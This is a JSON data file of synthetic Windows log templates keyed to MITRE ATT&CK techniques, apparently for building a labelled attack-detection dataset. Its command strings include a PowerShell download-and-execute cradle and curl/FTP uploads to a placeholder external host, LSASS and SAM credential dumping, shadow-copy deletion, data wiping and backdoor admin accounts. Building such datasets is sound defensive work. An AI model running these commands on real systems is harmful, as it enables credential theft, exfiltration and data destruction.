@@ -1,0 +1,973 @@
+{
+  "dataset_version": "1.0.0",
+  "note": "Technique IDs follow MITRE ATT&CK Enterprise. Verify each ID/tactic against attack.mitre.org before the viva. Command strings are synthetic log lines; @name@ marks values filled in by scripts/generate_dataset.py.",
+  "tactics": [
+    {
+      "id": 0,
+      "name": "Execution",
+      "mitre_id": "TA0002"
+    },
+    {
+      "id": 1,
+      "name": "Persistence",
+      "mitre_id": "TA0003"
+    },
+    {
+      "id": 2,
+      "name": "Credential Access",
+      "mitre_id": "TA0006"
+    },
+    {
+      "id": 3,
+      "name": "Discovery",
+      "mitre_id": "TA0007"
+    },
+    {
+      "id": 4,
+      "name": "Lateral Movement",
+      "mitre_id": "TA0008"
+    },
+    {
+      "id": 5,
+      "name": "Collection",
+      "mitre_id": "TA0009"
+    },
+    {
+      "id": 6,
+      "name": "Exfiltration",
+      "mitre_id": "TA0010"
+    },
+    {
+      "id": 7,
+      "name": "Impact",
+      "mitre_id": "TA0040"
+    }
+  ],
+  "techniques": {
+    "T1059.001": {
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "tactic": "Execution",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "powershell.exe",
+          "command": "powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\Users\\Public\\@file@.ps1",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "powershell.exe",
+          "command": "powershell.exe -nop -w hidden -enc <encoded_command>",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "EDR",
+          "process": "powershell.exe",
+          "command": "powershell.exe -c IEX (New-Object Net.WebClient).DownloadString('http://@ext@/@file@.ps1')",
+          "net": "to_external"
+        }
+      ]
+    },
+    "T1059.003": {
+      "name": "Command and Scripting Interpreter: Windows Command Shell",
+      "tactic": "Execution",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "cmd.exe",
+          "command": "cmd.exe /c C:\\Users\\@user@\\AppData\\Local\\Temp\\@file@.bat",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "cmd.exe",
+          "command": "cmd.exe /c start /b C:\\ProgramData\\@file@.exe",
+          "net": "local"
+        }
+      ]
+    },
+    "T1204.002": {
+      "name": "User Execution: Malicious File",
+      "tactic": "Execution",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "EDR",
+          "process": "winword.exe",
+          "command": "winword.exe /n C:\\Users\\@user@\\Downloads\\Invoice_@n@.docm (child process: cmd.exe)",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "EDR",
+          "process": "explorer.exe",
+          "command": "explorer.exe C:\\Users\\@user@\\Downloads\\@file@.lnk (child process: powershell.exe)",
+          "net": "local"
+        }
+      ]
+    },
+    "T1047": {
+      "name": "Windows Management Instrumentation",
+      "tactic": "Execution",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "wmic.exe",
+          "command": "wmic.exe process call create \"cmd.exe /c C:\\ProgramData\\@file@.exe\"",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "wmiprvse.exe",
+          "command": "wmiprvse.exe -secured -Embedding (spawned cmd.exe /c @file@.bat)",
+          "net": "local"
+        }
+      ]
+    },
+    "T1053.005": {
+      "name": "Scheduled Task/Job: Scheduled Task",
+      "tactic": "Persistence",
+      "templates": [
+        {
+          "event_type": "scheduled_task",
+          "source": "WindowsSecurity",
+          "process": "schtasks.exe",
+          "command": "schtasks.exe /create /tn \"Updater_@n@\" /tr C:\\ProgramData\\@file@.exe /sc onlogon",
+          "net": "local"
+        },
+        {
+          "event_type": "scheduled_task",
+          "source": "WindowsSecurity",
+          "process": "schtasks.exe",
+          "command": "schtasks.exe /create /tn \"SysCheck@n@\" /tr C:\\Users\\@user@\\AppData\\Roaming\\@file@.exe /sc daily /st 03:00",
+          "net": "local"
+        }
+      ]
+    },
+    "T1547.001": {
+      "name": "Boot or Logon Autostart Execution: Registry Run Keys",
+      "tactic": "Persistence",
+      "templates": [
+        {
+          "event_type": "registry_modification",
+          "source": "Sysmon",
+          "process": "reg.exe",
+          "command": "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater@n@ /d C:\\ProgramData\\@file@.exe",
+          "net": "local"
+        },
+        {
+          "event_type": "registry_modification",
+          "source": "Sysmon",
+          "process": "powershell.exe",
+          "command": "powershell.exe New-ItemProperty -Path HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run -Name Svc@n@ -Value C:\\ProgramData\\@file@.exe",
+          "net": "local"
+        }
+      ]
+    },
+    "T1543.003": {
+      "name": "Create or Modify System Process: Windows Service",
+      "tactic": "Persistence",
+      "templates": [
+        {
+          "event_type": "service_creation",
+          "source": "WindowsSecurity",
+          "process": "sc.exe",
+          "command": "sc.exe create SvcHost@n@ binPath= C:\\ProgramData\\@file@.exe start= auto",
+          "net": "local"
+        },
+        {
+          "event_type": "service_creation",
+          "source": "WindowsSecurity",
+          "process": "services.exe",
+          "command": "7045 new service installed: WinUpdateSvc@n@ (C:\\ProgramData\\@file@.exe)",
+          "net": "local"
+        }
+      ]
+    },
+    "T1136.001": {
+      "name": "Create Account: Local Account",
+      "tactic": "Persistence",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "WindowsSecurity",
+          "process": "net.exe",
+          "command": "net.exe user support@n@ <password> /add",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "WindowsSecurity",
+          "process": "net.exe",
+          "command": "net.exe localgroup administrators support@n@ /add",
+          "net": "local"
+        }
+      ]
+    },
+    "T1003.001": {
+      "name": "OS Credential Dumping: LSASS Memory",
+      "tactic": "Credential Access",
+      "templates": [
+        {
+          "event_type": "process_access",
+          "source": "Sysmon",
+          "process": "rundll32.exe",
+          "command": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump <lsass_pid> C:\\Windows\\Temp\\@file@.dmp full",
+          "net": "local"
+        },
+        {
+          "event_type": "process_access",
+          "source": "Sysmon",
+          "process": "procdump.exe",
+          "command": "procdump.exe -ma lsass.exe C:\\Windows\\Temp\\@file@.dmp",
+          "net": "local"
+        },
+        {
+          "event_type": "process_access",
+          "source": "EDR",
+          "process": "unknown.exe",
+          "command": "process @file@.exe opened handle to lsass.exe with PROCESS_VM_READ",
+          "net": "local"
+        }
+      ]
+    },
+    "T1003.002": {
+      "name": "OS Credential Dumping: Security Account Manager",
+      "tactic": "Credential Access",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "reg.exe",
+          "command": "reg.exe save HKLM\\SAM C:\\Windows\\Temp\\@file@.hiv",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "reg.exe",
+          "command": "reg.exe save HKLM\\SYSTEM C:\\Windows\\Temp\\@file@.hiv",
+          "net": "local"
+        }
+      ]
+    },
+    "T1003.003": {
+      "name": "OS Credential Dumping: NTDS",
+      "tactic": "Credential Access",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "ntdsutil.exe",
+          "command": "ntdsutil.exe \"ac i ntds\" ifm \"create full C:\\Windows\\Temp\\@file@\"",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "vssadmin.exe",
+          "command": "vssadmin.exe create shadow /for=C:",
+          "net": "local"
+        }
+      ]
+    },
+    "T1110.003": {
+      "name": "Brute Force: Password Spraying",
+      "tactic": "Credential Access",
+      "templates": [
+        {
+          "event_type": "authentication",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4625 failed logon for @tgt_user@ from @pivot@ (logon type 3, status 0xC000006A)",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "authentication",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4625 repeated failed logons across multiple accounts from @pivot@ (5 attempts in 60s)",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1558.003": {
+      "name": "Steal or Forge Kerberos Tickets: Kerberoasting",
+      "tactic": "Credential Access",
+      "templates": [
+        {
+          "event_type": "authentication",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4769 TGS request with RC4 encryption (0x17) for service MSSQLSvc/@host@",
+          "net": "to_internal"
+        },
+        {
+          "event_type": "authentication",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4769 multiple TGS requests for SPN accounts by @user@ in short window",
+          "net": "to_internal"
+        }
+      ]
+    },
+    "T1087.002": {
+      "name": "Account Discovery: Domain Account",
+      "tactic": "Discovery",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "net.exe",
+          "command": "net.exe user /domain",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "net.exe",
+          "command": "net.exe group \"Domain Admins\" /domain",
+          "net": "local"
+        }
+      ]
+    },
+    "T1046": {
+      "name": "Network Service Discovery",
+      "tactic": "Discovery",
+      "templates": [
+        {
+          "event_type": "network_connection",
+          "source": "Sysmon",
+          "process": "nmap.exe",
+          "command": "nmap.exe -sS -p 22,135,445,3389,5985 10.10.0.0/16",
+          "net": "to_internal"
+        },
+        {
+          "event_type": "network_connection",
+          "source": "Firewall",
+          "process": "powershell.exe",
+          "command": "Test-NetConnection sweep: multiple SYN to ports 445,3389,5985 on @dst@",
+          "net": "to_internal"
+        }
+      ]
+    },
+    "T1018": {
+      "name": "Remote System Discovery",
+      "tactic": "Discovery",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "nltest.exe",
+          "command": "nltest.exe /dclist:corp.local",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "cmd.exe",
+          "command": "cmd.exe /c net view /domain",
+          "net": "local"
+        }
+      ]
+    },
+    "T1082": {
+      "name": "System Information Discovery",
+      "tactic": "Discovery",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "systeminfo.exe",
+          "command": "systeminfo.exe",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "whoami.exe",
+          "command": "whoami.exe /all",
+          "net": "local"
+        }
+      ]
+    },
+    "T1083": {
+      "name": "File and Directory Discovery",
+      "tactic": "Discovery",
+      "templates": [
+        {
+          "event_type": "file_access",
+          "source": "EDR",
+          "process": "cmd.exe",
+          "command": "cmd.exe /c dir C:\\Users\\@user@\\Documents /s",
+          "net": "local"
+        },
+        {
+          "event_type": "file_access",
+          "source": "EDR",
+          "process": "powershell.exe",
+          "command": "powershell.exe Get-ChildItem -Recurse C:\\Shares -Include *.xlsx,*.docx",
+          "net": "local"
+        }
+      ]
+    },
+    "T1021.001": {
+      "name": "Remote Services: Remote Desktop Protocol",
+      "tactic": "Lateral Movement",
+      "templates": [
+        {
+          "event_type": "remote_logon",
+          "source": "WindowsSecurity",
+          "process": "svchost.exe",
+          "command": "4624 logon type 10 (RemoteInteractive) for @user@ from @pivot@",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "remote_logon",
+          "source": "WindowsSecurity",
+          "process": "mstsc.exe",
+          "command": "RDP session established from @pivot@ to @host@",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1021.002": {
+      "name": "Remote Services: SMB/Windows Admin Shares",
+      "tactic": "Lateral Movement",
+      "templates": [
+        {
+          "event_type": "network_connection",
+          "source": "Sysmon",
+          "process": "System",
+          "command": "SMB session setup to \\\\@host@\\ADMIN$ from @pivot@",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "network_connection",
+          "source": "WindowsSecurity",
+          "process": "System",
+          "command": "5145 admin share access \\\\@host@\\C$ by @user@ from @pivot@",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1021.006": {
+      "name": "Remote Services: Windows Remote Management",
+      "tactic": "Lateral Movement",
+      "templates": [
+        {
+          "event_type": "remote_logon",
+          "source": "WindowsSecurity",
+          "process": "wsmprovhost.exe",
+          "command": "WinRM shell session opened by @user@ from @pivot@",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "remote_logon",
+          "source": "Sysmon",
+          "process": "wsmprovhost.exe",
+          "command": "wsmprovhost.exe -Embedding (remote PowerShell from @pivot@)",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1570": {
+      "name": "Lateral Tool Transfer",
+      "tactic": "Lateral Movement",
+      "templates": [
+        {
+          "event_type": "file_modification",
+          "source": "Sysmon",
+          "process": "System",
+          "command": "remote file write C:\\Windows\\Temp\\@file@.exe via SMB from @pivot@",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "System",
+          "command": "new executable @file@.exe created over network share from @pivot@",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1550.002": {
+      "name": "Use Alternate Authentication Material: Pass the Hash",
+      "tactic": "Lateral Movement",
+      "templates": [
+        {
+          "event_type": "remote_logon",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4624 logon type 3 NTLM for @user@ from @pivot@ with no prior interactive logon",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "remote_logon",
+          "source": "WindowsSecurity",
+          "process": "lsass.exe",
+          "command": "4624 logon type 9 (NewCredentials) NTLM by @user@ from @pivot@",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1005": {
+      "name": "Data from Local System",
+      "tactic": "Collection",
+      "templates": [
+        {
+          "event_type": "file_access",
+          "source": "EDR",
+          "process": "powershell.exe",
+          "command": "powershell.exe Get-ChildItem C:\\Data -Recurse -Include *.xlsx,*.docx,*.pdf | Copy-Item",
+          "net": "local"
+        },
+        {
+          "event_type": "file_access",
+          "source": "EDR",
+          "process": "cmd.exe",
+          "command": "cmd.exe /c copy C:\\Users\\@user@\\Documents\\*.xlsx C:\\Windows\\Temp\\stage.tmp",
+          "net": "local"
+        }
+      ]
+    },
+    "T1039": {
+      "name": "Data from Network Shared Drive",
+      "tactic": "Collection",
+      "templates": [
+        {
+          "event_type": "file_access",
+          "source": "WindowsSecurity",
+          "process": "System",
+          "command": "5145 network share \\\\@host@\\Finance read of 480 files by @user@",
+          "net": "from_pivot"
+        },
+        {
+          "event_type": "file_access",
+          "source": "WindowsSecurity",
+          "process": "System",
+          "command": "5145 bulk read on \\\\@host@\\HR by @user@ (1200 file handles in 90s)",
+          "net": "from_pivot"
+        }
+      ]
+    },
+    "T1560.001": {
+      "name": "Archive Collected Data: Archive via Utility",
+      "tactic": "Collection",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "7z.exe",
+          "command": "7z.exe a -p<password> C:\\Windows\\Temp\\@file@.7z C:\\Data\\*",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "rar.exe",
+          "command": "rar.exe a -hp<password> C:\\Windows\\Temp\\@file@.rar C:\\Shares\\*",
+          "net": "local"
+        }
+      ]
+    },
+    "T1074.001": {
+      "name": "Data Staged: Local Data Staging",
+      "tactic": "Collection",
+      "templates": [
+        {
+          "event_type": "file_modification",
+          "source": "Sysmon",
+          "process": "robocopy.exe",
+          "command": "robocopy.exe C:\\Data C:\\Windows\\Temp\\stage /E",
+          "net": "local"
+        },
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "powershell.exe",
+          "command": "powershell.exe Copy-Item C:\\Shares\\* C:\\ProgramData\\stage -Recurse",
+          "net": "local"
+        }
+      ]
+    },
+    "T1213": {
+      "name": "Data from Information Repositories",
+      "tactic": "Collection",
+      "templates": [
+        {
+          "event_type": "database_query",
+          "source": "DBAudit",
+          "process": "sqlcmd.exe",
+          "command": "SELECT * FROM customers (rows returned: 250000) by @user@",
+          "net": "local"
+        },
+        {
+          "event_type": "database_query",
+          "source": "DBAudit",
+          "process": "sqlservr.exe",
+          "command": "bulk export of table dbo.accounts via bcp.exe (rows: 1200000)",
+          "net": "local"
+        }
+      ]
+    },
+    "T1041": {
+      "name": "Exfiltration Over C2 Channel",
+      "tactic": "Exfiltration",
+      "templates": [
+        {
+          "event_type": "network_connection",
+          "source": "Firewall",
+          "process": "svchost.exe",
+          "command": "outbound TCP 443 to @ext@ bytes_out=148MB over existing C2 channel",
+          "net": "to_external"
+        },
+        {
+          "event_type": "network_connection",
+          "source": "Firewall",
+          "process": "unknown.exe",
+          "command": "long-lived outbound TLS session to @ext@ with large upload (212MB)",
+          "net": "to_external"
+        }
+      ]
+    },
+    "T1048.003": {
+      "name": "Exfiltration Over Alternative Protocol: Unencrypted Non-C2",
+      "tactic": "Exfiltration",
+      "templates": [
+        {
+          "event_type": "network_connection",
+          "source": "Firewall",
+          "process": "curl.exe",
+          "command": "curl.exe -T C:\\Windows\\Temp\\@file@.7z ftp://@ext@/upload/",
+          "net": "to_external"
+        },
+        {
+          "event_type": "network_connection",
+          "source": "Firewall",
+          "process": "ftp.exe",
+          "command": "ftp.exe -s:C:\\Windows\\Temp\\@file@.txt @ext@",
+          "net": "to_external"
+        }
+      ]
+    },
+    "T1567.002": {
+      "name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+      "tactic": "Exfiltration",
+      "templates": [
+        {
+          "event_type": "data_transfer",
+          "source": "Proxy",
+          "process": "rclone.exe",
+          "command": "rclone.exe copy C:\\Windows\\Temp\\stage remote:backup --transfers 8",
+          "net": "to_external"
+        },
+        {
+          "event_type": "data_transfer",
+          "source": "Proxy",
+          "process": "powershell.exe",
+          "command": "POST upload to cloud storage endpoint from @user@ (size 96MB)",
+          "net": "to_external"
+        }
+      ]
+    },
+    "T1030": {
+      "name": "Data Transfer Size Limits",
+      "tactic": "Exfiltration",
+      "templates": [
+        {
+          "event_type": "data_transfer",
+          "source": "Firewall",
+          "process": "svchost.exe",
+          "command": "outbound chunked transfer 5MB x 40 to @ext@ (size-limited upload)",
+          "net": "to_external"
+        },
+        {
+          "event_type": "data_transfer",
+          "source": "Firewall",
+          "process": "unknown.exe",
+          "command": "periodic fixed-size uploads (10MB) to @ext@ every 60s",
+          "net": "to_external"
+        }
+      ]
+    },
+    "T1486": {
+      "name": "Data Encrypted for Impact",
+      "tactic": "Impact",
+      "templates": [
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "unknown.exe",
+          "command": "mass file rename: 3412 files renamed to *.locked in 60s by @file@.exe",
+          "net": "local"
+        },
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "unknown.exe",
+          "command": "high-entropy writes to 5120 files under C:\\Data by @file@.exe, ransom note README_RESTORE.txt created",
+          "net": "local"
+        }
+      ]
+    },
+    "T1490": {
+      "name": "Inhibit System Recovery",
+      "tactic": "Impact",
+      "templates": [
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "vssadmin.exe",
+          "command": "vssadmin.exe delete shadows /all /quiet",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "wbadmin.exe",
+          "command": "wbadmin.exe delete catalog -quiet",
+          "net": "local"
+        },
+        {
+          "event_type": "process_creation",
+          "source": "Sysmon",
+          "process": "bcdedit.exe",
+          "command": "bcdedit.exe /set {default} recoveryenabled no",
+          "net": "local"
+        }
+      ]
+    },
+    "T1489": {
+      "name": "Service Stop",
+      "tactic": "Impact",
+      "templates": [
+        {
+          "event_type": "service_stop",
+          "source": "WindowsSecurity",
+          "process": "net.exe",
+          "command": "net.exe stop \"SQLSERVERAGENT\" /y",
+          "net": "local"
+        },
+        {
+          "event_type": "service_stop",
+          "source": "WindowsSecurity",
+          "process": "sc.exe",
+          "command": "sc.exe stop VeeamBackupSvc",
+          "net": "local"
+        }
+      ]
+    },
+    "T1485": {
+      "name": "Data Destruction",
+      "tactic": "Impact",
+      "templates": [
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "sdelete.exe",
+          "command": "sdelete.exe -p 3 C:\\Data\\*",
+          "net": "local"
+        },
+        {
+          "event_type": "file_modification",
+          "source": "EDR",
+          "process": "unknown.exe",
+          "command": "bulk deletion of 8000 files under C:\\Shares by @file@.exe",
+          "net": "local"
+        }
+      ]
+    }
+  },
+  "tactic_to_techniques": {
+    "Execution": [
+      "T1059.001",
+      "T1059.003",
+      "T1204.002",
+      "T1047"
+    ],
+    "Persistence": [
+      "T1053.005",
+      "T1547.001",
+      "T1543.003",
+      "T1136.001"
+    ],
+    "Credential Access": [
+      "T1003.001",
+      "T1003.002",
+      "T1003.003",
+      "T1110.003",
+      "T1558.003"
+    ],
+    "Discovery": [
+      "T1087.002",
+      "T1046",
+      "T1018",
+      "T1082",
+      "T1083"
+    ],
+    "Lateral Movement": [
+      "T1021.001",
+      "T1021.002",
+      "T1021.006",
+      "T1570",
+      "T1550.002"
+    ],
+    "Collection": [
+      "T1005",
+      "T1039",
+      "T1560.001",
+      "T1074.001",
+      "T1213"
+    ],
+    "Exfiltration": [
+      "T1041",
+      "T1048.003",
+      "T1567.002",
+      "T1030"
+    ],
+    "Impact": [
+      "T1486",
+      "T1490",
+      "T1489",
+      "T1485"
+    ]
+  },
+  "generic_templates": [
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "cmd.exe",
+      "command": "cmd.exe /c whoami",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "cmd.exe",
+      "command": "cmd.exe /c dir",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "powershell.exe",
+      "command": "powershell.exe -NoProfile -Command Get-Process",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "powershell.exe",
+      "command": "powershell.exe -c Get-ChildItem",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "net.exe",
+      "command": "net.exe use",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "wmic.exe",
+      "command": "wmic.exe os get caption",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "rundll32.exe",
+      "command": "rundll32.exe shell32.dll,Control_RunDLL",
+      "net": "local"
+    },
+    {
+      "event_type": "network_connection",
+      "source": "Sysmon",
+      "process": "svchost.exe",
+      "command": "outbound TCP 443 to @ext@",
+      "net": "to_external"
+    }
+  ],
+  "benign_templates": [
+    {
+      "event_type": "authentication",
+      "source": "WindowsSecurity",
+      "process": "lsass.exe",
+      "command": "4624 logon type 2 interactive for @user@",
+      "net": "local"
+    },
+    {
+      "event_type": "dns_query",
+      "source": "Sysmon",
+      "process": "chrome.exe",
+      "command": "DNS query update.microsoft.com",
+      "net": "local"
+    },
+    {
+      "event_type": "network_connection",
+      "source": "Proxy",
+      "process": "chrome.exe",
+      "command": "HTTPS GET intranet.corp.local (200)",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "outlook.exe",
+      "command": "outlook.exe",
+      "net": "local"
+    },
+    {
+      "event_type": "file_access",
+      "source": "Sysmon",
+      "process": "explorer.exe",
+      "command": "open C:\\Users\\@user@\\Documents\\report.docx",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "svchost.exe",
+      "command": "svchost.exe -k netsvcs -p -s wuauserv",
+      "net": "local"
+    },
+    {
+      "event_type": "scheduled_task",
+      "source": "WindowsSecurity",
+      "process": "BackupAgent.exe",
+      "command": "BackupAgent.exe nightly job started",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "cmd.exe",
+      "command": "cmd.exe /c ipconfig",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "net.exe",
+      "command": "net.exe time",
+      "net": "local"
+    },
+    {
+      "event_type": "process_creation",
+      "source": "Sysmon",
+      "process": "powershell.exe",
+      "command": "powershell.exe Get-Date",
+      "net": "local"
+    }
+  ]
+}
